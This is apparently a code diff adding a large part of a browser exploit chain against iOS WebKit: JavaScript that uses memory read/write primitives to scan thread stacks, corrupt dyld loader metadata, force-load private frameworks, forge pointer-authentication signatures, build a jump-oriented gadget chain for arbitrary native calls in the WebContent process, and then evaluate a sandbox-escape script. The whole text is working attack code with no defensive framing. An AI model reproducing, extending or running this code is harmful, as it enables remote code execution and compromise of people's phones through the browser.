+          const stack_top = asPtr(p.read64(worker.thread + 0x18n));
+          worker.stack_top = stack_top;
+          print('stack_top: ' + px(stack_top));
+          if (!stack_bottom || !stack_top) {
+            print('dlopen1_miss|stack');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          p.create_jsstring = function (ptr, size) {
+            const res = 'a'.repeat(8);
+            const str = p.read64(p.addrof(res) + 8n);
+            p.write64(str, BigInt(size) << 32n | 0x1000n);
+            p.write64(str + 8n, ptr);
+            return res;
+          };
+          p.searchStackRW = function (begin, end, target) {
+            begin = asBi(begin);
+            end = asBi(end);
+            target = asBi(target);
+            if (!begin || !end || end <= begin || !target) return 0n;
+            const t48 = target & 0xffffffffffffn;
+            const t32 = target & 0xffffffffn;
+            const stop = end - begin > 0x100000n ? begin + 0x100000n : end;
+            for (let a = begin; a + 8n <= stop; a += 8n) {
+              const v = asBi(p.read64(a));
+              if ((v & 0xffffffffffffn) === t48) return a;
+              if ((v & 0xffffffffn) === t32 && isDyldCachePtr(v)) return a;
+            }
+            return 0n;
+          };
+          p.efficient_search = function (begin, end, bytes) {
+            const needle = String.fromCharCode(...bytes);
+            let finder = null;
+            try {
+              finder = p.create_jsstring(begin, end - begin);
+            } catch (eJs) {
+              print('search_js_err');
+            }
+            const t0 = Date.now();
+            let n = 0;
+            while (Date.now() - t0 < 8000) {
+              n++;
+              if (finder) {
+                try {
+                  const index = finder.indexOf(needle);
+                  if (index != -1) {
+                    print('index:' + index + '|try=' + n);
+                    return begin + BigInt(index);
+                  }
+                } catch (eIdx) {}
+              }
+              if ((n & 31) === 0) print('search_try|' + n);
+            }
+            print('search_miss|js|' + n);
+            const hit = p.searchStackRW(begin, end, p.dlopen_from_lambda_ret);
+            if (hit) {
+              print('search_rw|' + px(hit));
+              return hit;
+            }
+            print('search_miss');
+            return 0n;
+          };
+          const dyld_offset = offsets.dyld__RuntimeState_emptySlot - dyld_emptySlot - p.slide;
+          print('dyld_offset: ' + px(dyld_offset));
+          p.dlopen_from_lambda_ret = offsets.dyld__dlopen_from_lambda_ret - p.slide - dyld_offset;
+          print('p.dlopen_from_lambda_ret: ' + px(p.dlopen_from_lambda_ret));
+          print(px(asBi(p.read64(p.dlopen_from_lambda_ret))));
+          u64[0] = p.dlopen_from_lambda_ret;
+          const needle = [u8[0], u8[1], u8[2], u8[3]];
+          const search_result = p.efficient_search(stack_top, stack_bottom, needle);
+          print(`search_result:${px(search_result)}`);
+          if (!search_result) {
+            print('dlopen1_miss|stack');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          const use26 = ios26TrustedPAC();
+          const loader = use26 ? (search_result - 0x818n) : (search_result + 0x78n);
+          print('loader:' + px(loader) + '|slot=' + (use26 ? '26_x19+70' : '18_plus78'));
+          const interposingTuples = new BigUint64Array((use26 ? 0x140 : 0x100) * 2);
+          p.interposingTuples = interposingTuples;
+          const interposingTuples_data_ptr = interposingTuples.data();
+          print('interposingTuples_data_ptr:' + px(interposingTuples_data_ptr));
+          const prev_metadata = new BigUint64Array(4);
+          const prev_metadata_data_ptr = prev_metadata.data();
+          p.prev_metadata = prev_metadata;
+          p.prev_metadata_data_ptr = prev_metadata_data_ptr;
+          print('prev_metadata_data_ptr:' + px(prev_metadata_data_ptr));
+          prev_metadata[0] = prev_metadata_data_ptr | 1n;
+          prev_metadata[1] = 1n;
+          const metadata = new BigUint64Array(4);
+          const metadata_data_ptr = metadata.data();
+          print('metadata_data_ptr:' + px(metadata_data_ptr));
+          p.metadata1 = metadata;
+          metadata[0] = prev_metadata_data_ptr;
+          metadata[1] = metadata_data_ptr + 0x10n - interposingTuples_data_ptr | 1n;
+          p.write64(loader, p_InterposeTupleAll_buffer - 0x10n);
+          p.write64(loader + 8n, metadata_data_ptr + 0x10n);
+          if (use26) p.write64(loader + 0x10n, 0n);
+          p.write64(offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken, 0n);
+          if (use26) {
+            dyldSkipDlopenLock();
+            const tok = worker.threadPort || threadPortOf(worker.thread);
+            if (tok) write32n(p.TextToSpeech_NSBundle + 0x40n, tok);
+            seedTokenVerify(tok, 'park1');
+            findTTSMapSlot();
+            if (p.ttMap && p.ttMap.slot && p.ttMap.borrow) p.write64(p.ttMap.slot, p.ttMap.borrow);
+            const xojit = makeCString('/System/Library/PrivateFrameworks/XOJIT.framework/XOJIT');
+            const fireBundle = (p.ttMap && p.ttMap.borrow) ? p.ttMap.borrow : p.TextToSpeech_NSBundle;
+            rearmBundlePath(fireBundle, xojit);
+            if (p.spare_workers[0] && p.spare_workers[0].bitmap) {
+              plantClassOnBitmap(p.spare_workers[0].bitmap, offsets.AVFAudio__OBJC_CLASS__AVSpeechSynthesisVoice);
+            }
+            const spareTok = p.spare_workers[0] ? (p.spare_workers[0].threadPort || threadPortOf(p.spare_workers[0].thread)) : 0n;
+            if (spareTok) seedTokenVerify(spareTok, 'spare1');
+            atexitWake();
+            p.workerParked = true;
+            print('wake1|xojit_spare');
+            self.postMessage({ type: 'trigger_spare1' });
+            break;
+          }
+          p.write64(p.TextToSpeech_NSBundle + 0x40n, 0n);
+          p.write64(p.runtimeStateLock + 0x20n, 0n);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x10n, offsets.HOMEUI_cstring);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x18n, 0x3bn);
+          p.write64(offsets.libsystem_c__atexit_mutex + 0x20n, 0x101n);
+          print(`going to load AVSpeechSynthesisVoice`);
+          await loadObjcClass(offsets.AVFAudio__OBJC_CLASS__AVSpeechSynthesisVoice);
+          print(`succeeded to load`);
+          p.write64(offsets.libsystem_c__atexit_mutex + 0x20n, 0x102n);
+          p.write64(offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken, 0n);
+          p.write64(p.TextToSpeech_NSBundle + 0x40n, 0n);
+          p.write64(runtimeStateLock + 0x20n, 0n);
+          p.write64(p.TextToSpeech_NSBundle + 8n, 0x40008n);
+          p.write8(p.TextToSpeech_CFBundle + 0x34n, 0n);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x10n, offsets.PerfPowerServicesReader_cstring);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x18n, 0x5bn);
+          self.postMessage({
+            'type': 'trigger_dlopen2'
+          });
+          } catch (eD1) {
+            print('dlopen1_err|' + String(eD1).slice(0, 80));
+            try { postWorkerMessage({ type: 'worker_rw_ready', method: 'dlopen1_err' }); } catch (ePm) {}
+          }
+          break;
+        }
+      case 'check_wake1':
+        {
+          try {
+            if (p.ttMap && p.ttMap.slot && p.ttMap.orig) p.write64(p.ttMap.slot, p.ttMap.orig);
+          } catch (eR) {}
+          p.workerParked = false;
+          atexitHold();
+          p.write64(p.offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken, 0n);
+          p.write64(p.TextToSpeech_NSBundle + 8n, 0x40008n);
+          p.write8(p.TextToSpeech_CFBundle + 0x34n, 0n);
+          if (ios26TrustedPAC()) {
+            rearmBundlePath(p.TextToSpeech_NSBundle, makeCString('/usr/lib/libARI.dylib'));
+          } else {
+            p.write64(p.offsets.CFNetwork__gConstantCFStringValueTable + 0x10n, p.offsets.libARI_cstring);
+            p.write64(p.offsets.CFNetwork__gConstantCFStringValueTable + 0x18n, 0x15n);
+            p.write64(p.TextToSpeech_CFBundle + 0x68n, p.offsets.CFNetwork__gConstantCFStringValueTable);
+          }
+          const w2 = p.dlopen_workers.find(w => markerTag(w.id) === 0x22222222n) || p.dlopen_workers[1];
+          if (w2) seedTokenVerify(w2.threadPort || threadPortOf(w2.thread), 'park2');
+          print('wake1_done|park2');
+          self.postMessage({ type: 'trigger_dlopen2' });
+          break;
+        }
+      case 'check_dlopen2':
+        {
+          try {
+          const {
+            offsets
+          } = p;
+          print('check_dlopen2');
+          const worker = p.dlopen_workers.find(w => markerTag(w.id) === 0x22222222n) || p.dlopen_workers[1];
+          print(`worker.thread: ${px(worker && worker.thread)}`);
+          if (!worker || !worker.thread) {
+            print('dlopen2_miss|thread');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          const stack_bottom = asPtr(p.read64(worker.thread + 0x10n));
+          worker.stack_bottom = stack_bottom;
+          print(`stack_bottom: ${px(stack_bottom)}`);
+          const stack_top = asPtr(p.read64(worker.thread + 0x18n));
+          worker.stack_top = stack_top;
+          print(`stack_top: ${px(stack_top)}`);
+          if (!stack_bottom || !stack_top) {
+            print('dlopen2_miss|stack');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          u64[0] = p.dlopen_from_lambda_ret;
+          const needle = [u8[0], u8[1], u8[2], u8[3]];
+          const search_result = p.efficient_search(stack_top, stack_bottom, needle);
+          print(`search_result:${px(search_result)}`);
+          if (!search_result) {
+            print('dlopen2_miss|stack');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          const use26 = ios26TrustedPAC();
+          const loader = use26 ? (search_result - 0x818n) : (search_result + 0x78n);
+          print('loader:' + px(loader) + '|slot=' + (use26 ? '26_x19+70' : '18_plus78'));
+          const metadata = new BigUint64Array(4);
+          const metadata_data_ptr = metadata.data();
+          print('metadata_data_ptr:' + px(metadata_data_ptr));
+          p.metadata1 = metadata;
+          metadata[0] = p.prev_metadata_data_ptr;
+          metadata[1] = metadata_data_ptr + 0x10n - 0x100n | 1n;
+          p.write64(loader, p.p_InterposeTupleAll_size - 0x10n);
+          p.write64(loader + 8n, metadata_data_ptr + 0x10n);
+          if (use26) p.write64(loader + 0x10n, 0n);
+          if (use26) {
+            dyldSkipDlopenLock();
+            const tok = worker.threadPort || threadPortOf(worker.thread);
+            if (tok) write32n(p.TextToSpeech_NSBundle + 0x40n, tok);
+            seedTokenVerify(tok, 'park2');
+            findTTSMapSlot();
+            if (p.ttMap && p.ttMap.slot && p.ttMap.borrow) p.write64(p.ttMap.slot, p.ttMap.borrow);
+            const homeui = makeCString('/System/Library/PrivateFrameworks/HomeUI.framework/HomeUI');
+            const fireBundle = (p.ttMap && p.ttMap.borrow) ? p.ttMap.borrow : p.TextToSpeech_NSBundle;
+            rearmBundlePath(fireBundle, homeui);
+            if (p.spare_workers[1] && p.spare_workers[1].bitmap) {
+              plantClassOnBitmap(p.spare_workers[1].bitmap, offsets.AVFAudio__OBJC_CLASS__AVSpeechUtterance);
+            }
+            const spareTok2 = p.spare_workers[1] ? (p.spare_workers[1].threadPort || threadPortOf(p.spare_workers[1].thread)) : 0n;
+            if (spareTok2) seedTokenVerify(spareTok2, 'spare2');
+            atexitWake();
+            p.workerParked = true;
+            print('wake2|homeui_spare');
+            self.postMessage({ type: 'trigger_spare2' });
+            break;
+          }
+          p.write64(offsets.libsystem_c__atexit_mutex + 0x20n, 0x101n);
+          p.write64(offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken, 0n);
+          p.write64(p.TextToSpeech_NSBundle + 0x40n, 0n);
+          p.write64(p.runtimeStateLock + 0x20n, 0n);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x10n, offsets.libGPUCompilerImplLazy_cstring);
+          p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x18n, 0x5en);
+          await loadObjcClass(offsets.AVFAudio__OBJC_CLASS__AVSpeechUtterance);
+          await finishInterposeAndSign(offsets);
+          } catch (eD2) {
+            print('dlopen2_err|' + String(eD2).slice(0, 80));
+            try { postWorkerMessage({ type: 'worker_rw_ready', method: 'dlopen2_err' }); } catch (ePm) {}
+          }
+          break;
+        }
+      case 'check_wake2':
+        {
+          try {
+            if (p.ttMap && p.ttMap.slot && p.ttMap.orig) p.write64(p.ttMap.slot, p.ttMap.orig);
+          } catch (eR2) {}
+          p.workerParked = false;
+          atexitSilent();
+          await finishInterposeAndSign(p.offsets);
+          break;
+        }
+      case 'setup_fcall':
+      case 'setup_fcall_26':
+        {
+          try {
+          const {
+            offsets
+          } = p;
+          const paciza_invoker = rd64(offsets.ImageIO__gFunc_CMPhotoCompressionCreateContainerFromImageExt);
+          print(`paciza_invoker: ${px(paciza_invoker)}`);
+          const paciza_security_invoker_1 = p.read64(offsets.ImageIO__gFunc_CMPhotoCompressionCreateDataContainerFromImage);
+          print(`paciza_security_invoker_1: ${paciza_security_invoker_1.hex()}`);
+          const paciza_security_invoker_2 = p.read64(offsets.ImageIO__gFunc_CMPhotoCompressionSessionAddAuxiliaryImage);
+          print(`paciza_security_invoker_2: ${paciza_security_invoker_2.hex()}`);
+          const paciza_dlopen = p.read64(offsets.ImageIO__gFunc_CMPhotoCompressionSessionAddAuxiliaryImageFromDictionaryRepresentation);
+          print(`paciza_dlopen: ${paciza_dlopen.hex()}`);
+          const paciza_dlsym = p.read64(offsets.ImageIO__gFunc_CMPhotoCompressionSessionAddCustomMetadata);
+          print(`paciza_dlsym: ${paciza_dlsym.hex()}`);
+          const paciza_signPointer = p.read64(offsets.ImageIO__gFunc_CMPhotoCompressionSessionAddExif);
+          print(`paciza_signPointer: ${paciza_signPointer.hex()}`);
+          const gSecurityd = new BigUint64Array(0x100 / 8);
+          const gSecurityd_data_ptr = gSecurityd.data();
+          try {
+            p.realGSecurityd = p.read64(offsets.Security__gSecurityd);
+            if (p.realGSecurityd) {
+              for (let gi = 0n; gi < 0x20n; ++gi) gSecurityd[Number(gi)] = p.read64(p.realGSecurityd + gi * 8n);
+            }
+          } catch (eGs) { p.realGSecurityd = 0n; }
+          p.write64(offsets.Security__gSecurityd, gSecurityd_data_ptr);
+          const slowFcallResult = new BigUint64Array(0x10 / 8);
+          const slowFcallResult_data_ptr = slowFcallResult.data();
+          slowFcallResult[8 / 8] = slowFcallResult_data_ptr - 0x18n;
+          p.slowFcallResult = slowFcallResult;
+          const invoker_x0 = new BigUint64Array(0x58);
+          const invoker_x0_data_ptr = invoker_x0.data();
+          const invoker_arg = new BigUint64Array(0x10);
+          const invoker_arg_data_ptr = invoker_arg.data();
+          invoker_x0[0x18 / 8] = invoker_x0_data_ptr;
+          invoker_x0[0x20 / 8] = slowFcallResult_data_ptr;
+          invoker_arg[0 / 8] = paciza_security_invoker_1;
+          invoker_arg[8 / 8] = invoker_x0_data_ptr;
+          p.write64(offsets.WebCore__TelephoneNumberDetector_phoneNumbersScanner_value, invoker_arg_data_ptr);
+          p.write64(offsets.WebCore__softLinkDDDFAScannerFirstResultInUnicharArray, paciza_security_invoker_1);
+          try {
+            if (offsets.WebCore__TND_supportedFlag) p.write8(offsets.WebCore__TND_supportedFlag, 1n);
+            if (offsets.WebCore__TND_scannerOnce) p.write64(offsets.WebCore__TND_scannerOnce, 0xffffffffffffffffn);
+            if (offsets.WebCore__TND_scannerObject) p.write64(offsets.WebCore__TND_scannerObject, invoker_x0_data_ptr);
+            armTelephoneGate(p);
+          } catch (eArm) { print('tnd_arm_err|' + eArm); }
+          function slow_fcall_1(pc, x0 = 0n, x1 = 0n, x2 = 0n) {
+            try { armTelephoneGate(p); } catch (eG) {}
+            invoker_arg[0 / 8] = paciza_security_invoker_1;
+            p.write64(offsets.WebCore__softLinkDDDFAScannerFirstResultInUnicharArray, paciza_security_invoker_1);
+            if (ios26TrustedPAC()) gSecurityd[0x80 / 8] = pc;
+            else gSecurityd[0x78 / 8] = pc;
+            p.write64(offsets.Security__gSecurityd, gSecurityd_data_ptr);
+            invoker_x0[0x28 / 8] = x0;
+            invoker_x0[0x30 / 8] = x1;
+            invoker_x0[0x38 / 8] = x2;
+            const SENTINEL = 0xc10c10c10c10c10n;
+            slowFcallResult[0] = SENTINEL;
+            return new Promise(r => {
+              slow_fcall_resolve = function (val) {
+                slow_fcall_resolve = null;
+                try {
+                  if (p.realGSecurityd) p.write64(offsets.Security__gSecurityd, p.realGSecurityd);
+                } catch (eRs) {}
+                r(val);
+              };
+              self.postMessage({
+                type: 'slow_fcall',
+                resultPtr: slowFcallResult_data_ptr.toString(),
+                sentinel: SENTINEL.toString()
+              });
+              setTimeout(function () {
+                if (slow_fcall_resolve) slow_fcall_resolve(0xdeaddeadn);
+              }, 3000);
+            });
+          }
+          function slow_fcall_2(pc, x0 = 0n, x1 = 0n, x2 = 0n, x3 = 0n, x4 = 0n, x5 = 0n) {
+            invoker_arg[0 / 8] = paciza_security_invoker_2;
+            gSecurityd[0xb8 / 8] = pc;
+            invoker_x0[0x28 / 8] = x0;
+            invoker_x0[0x30 / 8] = x1;
+            invoker_x0[0x38 / 8] = x2;
+            invoker_x0[0x40 / 8] = x3;
+            invoker_x0[0x48 / 8] = x4;
+            invoker_x0[0x50 / 8] = x5;
+            return new Promise(r => {
+              slow_fcall_resolve = r;
+              self.postMessage({
+                type: 'slow_fcall'
+              });
+            });
+          }
+          const rope_resolver = [];
+          function resolve_rope(str) {
+            delete rope_resolver[str];
+          }
+          function slow_dlopen(filename, flags) {
+            filename = filename + '\0';
+            resolve_rope(filename);
+            const name_ptr = p.read64(p.read64(p.addrof(filename) + 8n) + 8n);
+            return slow_fcall_1(paciza_dlopen, name_ptr, flags);
+          }
+          function slow_dlsym(handle, symbol) {
+            symbol = symbol + '\0';
+            resolve_rope(symbol);
+            const symbol_ptr = p.read64(p.read64(p.addrof(symbol) + 8n) + 8n);
+            return slow_fcall_1(paciza_dlsym, handle, symbol_ptr);
+          }
+          const signPointer_self = new BigUint64Array(4);
+          const signPointer_self_addr = p.read64(p.addrof(signPointer_self) + 0x10n);
+          function slow_pacia(ptr, ctx) {
+            signPointer_self[0] = 0x80010000_00000000n | ctx >> 48n << 32n;
+            return slow_fcall_1(paciza_signPointer, signPointer_self_addr, ctx, ptr);
+          }
+          function slow_pacib(ptr, ctx) {
+            signPointer_self[0] = 0x80030000_00000000n | ctx >> 48n << 32n;
+            return slow_fcall_1(paciza_signPointer, signPointer_self_addr, ctx, ptr);
+          }
+          const libsystem_pthread = await slow_dlopen('/usr/lib/system/libsystem_pthread.dylib', 1n);
+          print(`libsystem_pthread: ${libsystem_pthread.hex()}`);
+          const libsystem_malloc = await slow_dlopen("/usr/lib/system/libsystem_malloc.dylib", 0n);
+          print(`libsystem_malloc: ${libsystem_malloc.hex()}`);
+          if (libsystem_malloc === 0n || libsystem_malloc === 0xdeaddeadn) {
+            print('fcall_selftest_fail|dlopen_malloc');
+            self.postMessage({ type: 'ios26_worker_failed', reason: 'fcall_selftest' });
+            break;
+          }
+          const signed_pthread_create = await slow_dlsym(libsystem_pthread, 'pthread_create');
+          offsets.pthread_create = biNoPAC(asBi(signed_pthread_create));
+          print(`signed_pthread_create: ${px(signed_pthread_create)}`);
+          const paciza_malloc = await slow_dlsym(libsystem_malloc, 'malloc');
+          offsets.malloc = biNoPAC(asBi(paciza_malloc));
+          print(`paciza_malloc: ${px(paciza_malloc)}`);
+          if (paciza_malloc === 0n || paciza_malloc === 0xdeaddeadn) {
+            print('fcall_selftest_fail|dlsym_malloc');
+            self.postMessage({ type: 'ios26_worker_failed', reason: 'fcall_selftest' });
+            break;
+          }
+          print('fcall_selftest|ok|' + px(paciza_malloc));
+          if (globalThis.ios26_offsets_trusted === true || !offsets.gadget_loop_3_ios184) {
+            print('fcall_slow_only|no_jop');
+            p.fcall = function (pc, x0 = 0n, x1 = 0n, x2 = 0n) {
+              return slow_fcall_1(pc, x0, x1, x2);
+            };
+            p.dlopen = slow_dlopen;
+            p.dlsym = slow_dlsym;
+            globalThis.fcall = p.fcall;
+            if (ios26NeedSbxHold()) {
+              print('sbx_hold|need_jop_mach_msg_7arg');
+            } else {
+              print('fcall_go|angle14174');
+            }
+            self.postMessage({ type: 'fcall_ready', method: 'slow_fcall' });
+            break;
+          }
+          const gadget_control_1 = offsets.gadget_control_1_ios184;
+          print(`gadget_control_1:${gadget_control_1.hex()}`);
+          const gadget_control_2 = offsets.gadget_control_2_ios184;
+          print(`gadget_control_2:${gadget_control_2.hex()}`);
+          const gadget_control_3 = offsets.gadget_control_3_ios184;
+          print(`gadget_control_3: ${gadget_control_3.hex()}`);
+          const gadget_loop_1 = offsets.gadget_loop_1_ios184;
+          print(`gadget_loop_1: ${gadget_loop_1.hex()}`);
+          const gadget_loop_2 = offsets.gadget_loop_2_ios184;
+          print(`gadget_loop_2: ${gadget_loop_2.hex()}`);
+          const gadget_loop_3 = offsets.gadget_loop_3_ios184;
+          print(`gadget_loop_3: ${gadget_loop_3.hex()}`);
+          const gadget_set_all_registers = offsets.gadget_set_all_registers_ios184;
+          print(`gadget_set_all_registers: ${gadget_set_all_registers.hex()}`);
+          const paciza_gadget_loop_1 = await slow_pacia(gadget_loop_1, 0n);
+          print(`paciza_gadget_loop_1: ${paciza_gadget_loop_1.hex()}`);
+          const paciza_gadget_loop_2 = await slow_pacia(gadget_loop_2, 0n);
+          print(`paciza_gadget_loop_2: ${paciza_gadget_loop_2.hex()}`);
+          const paciza_gadget_loop_3 = await slow_pacia(gadget_loop_3, 0n);
+          print(`paciza_gadget_loop_3: ${paciza_gadget_loop_3.hex()}`);
+          const paciza_gadget_control_2 = await slow_pacia(gadget_control_2, 0n);
+          print(`paciza_gadget_control_2: ${paciza_gadget_control_2.hex()}`);
+          const paciza_gadget_control_3 = await slow_pacia(gadget_control_3, 0n);
+          print(`paciza_gadget_control_3: ${paciza_gadget_control_3.hex()}`);
+          const paciza_gadget_control_3_4 = await slow_pacia(gadget_control_3 + 4n, 0n);
+          print(`paciza_gadget_control_3_4: ${paciza_gadget_control_3_4.hex()}`);
+          const paciza_gadget_set_all_registers = await slow_pacia(gadget_set_all_registers, 0n);
+          print(`paciza_gadget_set_all_registers: ${paciza_gadget_set_all_registers.hex()}`);
+          const jop_thread = new BigUint64Array(0x20 / 8);
+          const jop_thread_data_ptr = jop_thread.data();
+          const x0_u64 = new BigUint64Array(0x20 / 8);
+          const x0 = x0_u64.data();
+          x0_u64[8 / 8] = paciza_gadget_loop_3;
+          await slow_fcall_2(signed_pthread_create, jop_thread_data_ptr, 0n, paciza_gadget_loop_3, x0);
+          print('WebContent fcall thread has been spawned!!');
+          const pthread_node = jop_thread[0];
+          print(`pthread_node:${pthread_node.hex()}`);
+          const jop_stack_top = p.read64(pthread_node + 0xb8n);
+          print(`jop_stack_top:${jop_stack_top.hex()}`);
+          const jop_stack_bottom = jop_stack_top + 0x88000n;
+          print(`jop_stack_bottom:${jop_stack_bottom.hex()}`);
+          const x19_u64 = new BigUint64Array(0x500 / 8);
+          const x19_f64 = new Float64Array(x19_u64.buffer);
+          const x19 = x19_u64.data();
+          print(`x19: ${x19.hex()}`);
+          const x22_u64 = new BigUint64Array(0x20 / 8);
+          const x22 = x22_u64.data();
+          print(`x22: ${x22.hex()}`);
+          const x20_u64 = new BigUint64Array(0x30 / 8);
+          const x20 = x20_u64.data();
+          print(`x20: ${x20.hex()}`);
+          const stack_u64 = new BigUint64Array(0x88000 / 8);
+          const stack = stack_u64.data();
+          print(`stack: ${stack.hex()}`);
+          const paciza_gadget_control_1 = await slow_pacia(gadget_control_1, 0n);
+          print(`paciza_gadget_control_1: ${paciza_gadget_control_1.hex()}`);
+          const pacib_gadget_loop_1_0x80020 = await slow_pacib(gadget_loop_1, stack + 0x80020n);
+          print(`pacib_gadget_loop_1_0x80020: ${pacib_gadget_loop_1_0x80020.hex()}`);
+          const pacib_gadget_loop_1_0x800c0 = await slow_pacib(gadget_loop_1, stack + 0x800c0n);
+          print(`pacib_gadget_loop_1_0x800c0: ${pacib_gadget_loop_1_0x800c0.hex()}`);
+          const pacib_gadget_loop_2_0x80010 = await slow_pacib(gadget_loop_2, stack + 0x80010n);
+          print(`pacib_gadget_loop_2_0x80010: ${pacib_gadget_loop_2_0x80010.hex()}`);
+          const pacib_gadget_loop_2_0x800b0 = await slow_pacib(gadget_loop_2, stack + 0x800b0n);
+          print(`pacib_gadget_loop_2_0x800b0: ${pacib_gadget_loop_2_0x800b0.hex()}`);
+          const MAGIC = 123.456;
+          p.write64(jop_stack_bottom - 0x4fa0n, stack + 0x80000n);
+          p.write64(jop_stack_bottom - 0x4f98n, await slow_pacib(gadget_loop_1, jop_stack_top + 0x83070n));
+          p.write64(jop_stack_bottom - 0x4fb0n, x20);
+          p.write64(jop_stack_bottom - 0x4fa8n, x19);
+          p.write64(jop_stack_bottom - 0x4fc0n, x22);
+          x19_f64[0x20 / 8] = MAGIC;
+          x19_u64[0 / 8] = paciza_gadget_loop_1;
+          x0_u64[8 / 8] = paciza_gadget_control_1;
+          while (x19_f64[0x20 / 8] === MAGIC);
+          stack_u64[0x80008 / 8] = pacib_gadget_loop_2_0x80010;
+          x19_f64[8 / 8] = MAGIC;
+          x20_u64[0x10 / 8] = paciza_gadget_loop_2;
+          x19_u64[0 / 8] = paciza_gadget_control_2;
+          while (x19_f64[8 / 8] == MAGIC);
+          x20_u64[0x20 / 8] = paciza_malloc;
+          x20_u64[0x28 / 8] = 0n;
+          stack_u64[0x80018 / 8] = pacib_gadget_loop_1_0x80020;
+          x19_f64[0x20 / 8] = MAGIC;
+          x19_u64[0 / 8] = paciza_gadget_loop_1;
+          x20_u64[0x10 / 8] = paciza_gadget_control_3;
+          while (x19_f64[0x20 / 8] === MAGIC);
+          stack_u64[0x800a8 / 8] = pacib_gadget_loop_2_0x800b0;
+          x19_f64[8 / 8] = MAGIC;
+          x20_u64[0x10 / 8] = paciza_gadget_loop_2;
+          x19_u64[0 / 8] = paciza_gadget_set_all_registers;
+          while (x19_f64[8 / 8] === MAGIC);
+          stack_u64[0x800b0 / 8] = stack + 0x80000n;
+          stack_u64[0x800b8 / 8] = pacib_gadget_loop_1_0x800c0;
+          x19_f64[0x20 / 8] = MAGIC;
+          x19_u64[0 / 8] = paciza_gadget_loop_1;
+          x20_u64[0x10 / 8] = paciza_gadget_control_3_4;
+          while (x19_f64[0x20 / 8] === MAGIC);
+          const cache = new Map();
+          const signPointer = paciza_signPointer.noPAC();
+          cache.set(signPointer, paciza_signPointer);
+          function pacia(ptr, ctx) {
+            signPointer_self[0] = 0x80010000_00000000n | ctx >> 48n << 32n;
+            return fcall(signPointer, signPointer_self_addr, ctx, ptr);
+          }
+          function fcall(pc, ...args) {
+            if (!cache.has(pc)) {
+              cache.set(pc, pacia(pc, 0n));
+            }
+            const signed_pc = cache.get(pc);
+            stack_u64[0x80008 / 8] = pacib_gadget_loop_2_0x80010;
+            x19_f64[8 / 8] = MAGIC;
+            x20_u64[0x10 / 8] = paciza_gadget_loop_2;
+            performance.now();
+            x19_u64[0 / 8] = paciza_gadget_control_2;
+            while (x19_f64[8 / 8] === MAGIC);
+            x20_u64[0x20 / 8] = signed_pc;
+            x20_u64[0x28 / 8] = 0n;
+            stack_u64[0x80018 / 8] = pacib_gadget_loop_1_0x80020;
+            x19_f64[0x20 / 8] = MAGIC;
+            x19_u64[0 / 8] = paciza_gadget_loop_1;
+            performance.now();
+            x20_u64[0x10 / 8] = paciza_gadget_control_3;
+            while (x19_f64[0x20 / 8] === MAGIC);
+            for (let i = 0; i < args.length && i < 8; ++i) {
+              stack_u64[0x80098 / 8 - i] = args[i];
+            }
+            stack_u64[0x800a8 / 8] = pacib_gadget_loop_2_0x800b0;
+            x19_f64[8 / 8] = MAGIC;
+            x20_u64[0x10 / 8] = paciza_gadget_loop_2;
+            performance.now();
+            x19_u64[0 / 8] = paciza_gadget_set_all_registers;
+            while (x19_f64[8 / 8] === MAGIC);
+            x19_f64[0x20 / 8] = MAGIC;
+            x19_u64[0 / 8] = paciza_gadget_loop_1;
+            performance.now();
+            x20_u64[0x10 / 8] = paciza_gadget_control_3_4;
+            while (x19_f64[0x20 / 8] === MAGIC);
+            return x19_u64[0x20 / 8];
+          }
+          const unsigned_dlopen = paciza_dlopen.noPAC();
+          const unsigned_dlsym = paciza_dlsym.noPAC();
+          function dlopen(filename, flags) {
+            filename = filename + '\0';
+            resolve_rope(filename);
+            const name_ptr = p.read64(p.read64(p.addrof(filename) + 8n) + 8n);
+            return fcall(unsigned_dlopen, name_ptr, flags);
+          }
+          p.dlopen = dlopen;
+          function dlsym(handle, symbol) {
+            symbol = symbol + '\0';
+            resolve_rope(symbol);
+            const symbol_ptr = p.read64(p.read64(p.addrof(symbol) + 8n) + 8n);
+            return fcall(unsigned_dlsym, handle, symbol_ptr);
+          }
+          p.dlsym = dlsym;
+          const libsystem_c = dlopen('/usr/lib/system/libsystem_c.dylib', 1n);
+          const fopen = dlsym(libsystem_c, 'fopen').noPAC();
+          const fopen_mode_str = 'w';
+          const fopen_mode_ptr = p.read64(p.read64(p.addrof(fopen_mode_str) + 8n) + 8n);
+          function log(msg) {
+            if (true) {
+              const elapsed = parseInt(Date.now() - rce_begin);
+              const path = ("/(" + elapsed + ") ").padEnd(15) + msg.toString().replaceAll('/', '|') + '\0';
+              resolve_rope(path);
+              const path_ptr = p.read64(p.read64(p.addrof(path) + 8n) + 8n);
+              fcall(fopen, path_ptr, fopen_mode_ptr);
+            }
+          }
+          if (!ios26TrustedPAC()) {
+            offsets.libsystem_kernel__thread_terminate = p.slide + 0x1D3D6F244n;
+          }
+          function suspend_worker(worker) {
+            const port = p.read32(worker.thread + 0x34n);
+            return fcall(offsets.libsystem_kernel__thread_suspend, port);
+          }
+          for (const worker of p.dlopen_workers) {
+            suspend_worker(worker);
+          }
+          function fcall_close() {
+            x19_u64[0 / 8] = pacia(offsets.pthread_exit, 0n);
+          }
+          const rce_end = Date.now();
+          log(`-`.repeat(0x28));
+          self.postMessage({ type: 'fcall_ready' });
+          try {
+            const sbx0_script = getJS('sbx0_main_26.js');
+            log('sbx0_main_26 loaded:' + (sbx0_script ? sbx0_script.length : 0));
+            if (sbx0_script) eval(sbx0_script);
